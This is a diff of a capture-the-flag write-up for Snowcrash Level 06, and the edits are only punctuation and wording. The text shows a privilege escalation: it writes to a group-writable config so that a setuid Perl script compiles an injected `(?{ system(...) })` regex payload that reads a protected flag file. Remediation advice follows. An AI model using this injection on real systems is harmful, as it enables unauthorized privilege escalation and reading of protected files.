@@ -1,6 +1,6 @@
-# Snowcrash — Level 06
+# Snowcrash - Level 06
 
-**Objective:** escalate from `level06` to `flag06` and read the flag.
+**Objective:** read the flag `flag06`.
 
 ---
 
@@ -11,7 +11,7 @@ id
 # groups: level06, levelgroup, raven
 ```
 
-The `raven` group is new — enumerate what it owns:
+The `raven` group is new - enumerate what it owns:
 
 ```bash
 find / -group raven 2>/dev/null
@@ -32,7 +32,7 @@ retention_days   = 7
 loglevel_pattern = ^(DEBUG|INFO|WARN|ERROR):
 ```
 
-`loglevel_pattern` is a regex read from a writable file — worth investigating.
+`loglevel_pattern` is a regex read from a writable file - worth investigating.
 
 ```bash
 ls -la /etc/raven/
@@ -86,7 +86,7 @@ cp /etc/raven/raven.conf /tmp/raven.conf.bak
 
 Two things change:
 
-- `log_dir` → point it at a directory we control. The original `/var/log/snowcrash` may not have files, and `process_log_file` is never reached if there's nothing to open — meaning the pattern is never compiled.
+- `log_dir` → point it at a directory we control. The original `/var/log/snowcrash` may not have files, and `process_log_file` is never reached if there's nothing to open - meaning the pattern is never compiled.
 - `loglevel_pattern` → the payload. The parser strips `#` (comment) and trailing whitespace from values, so the payload must contain **no `#` and no trailing whitespace**.
 
 ```bash
@@ -99,7 +99,7 @@ loglevel_pattern = (?{ system("/bin/sh","-c","cat /home/flag06/.flag > /tmp/leve
 EOF
 ```
 
-- `(?{ ... })` is a zero-width assertion — it matches at position 0 of **any** line, so the first line of the first log file triggers it.
+- `(?{ ... })` is a zero-width assertion - it matches at position 0 of **any** line, so the first line of the first log file triggers it.
 - `system("/bin/sh","-c",...)` with three args always execs `/bin/sh -c`, regardless of Perl's shell-metachar heuristic. Our payload contains `>`, `;` so we want the shell explicit.
 - `chmod 666` on the output ensures `level06` can read it after `flag06` writes it.
 
@@ -114,7 +114,7 @@ chmod 755 /tmp/snowcrash_logs
 chmod 644 /tmp/snowcrash_logs/trigger.log
 ```
 
-The line content doesn't matter — the zero-width assertion fires on it.
+The line content doesn't matter - the zero-width assertion fires on it.
 
 ### 4. Trigger
 
@@ -182,11 +182,11 @@ cp /tmp/raven.conf.bak /etc/raven/raven.conf
 
 ## Remediation
 
-- **Remove `use re 'eval';`** — the script does not need executable regex assertions.
+- **Remove `use re 'eval';`** - the script does not need executable regex assertions.
 - **Validate `loglevel_pattern` structurally** against an allowlist, e.g.:
   ```perl
   die "bad pattern" unless $CONFIG{loglevel_pattern} =~ /^\(\?\w[\w:|]*\)$/;
   ```
 - **Protect the config file**: root-owned `0644`, or `0640` with a dedicated read-only service user. Never group-writable by a group the invoking user belongs to.
-- **Drop setuid** where possible — run `raven.pl` under a dedicated, low-privilege service account via systemd.
+- **Drop setuid** where possible - run `raven.pl` under a dedicated, low-privilege service account via systemd.
 - **Do not build `system(...)` arguments** from data the config file can influence. If unavoidable, use the 3-arg form with fixed arguments only.
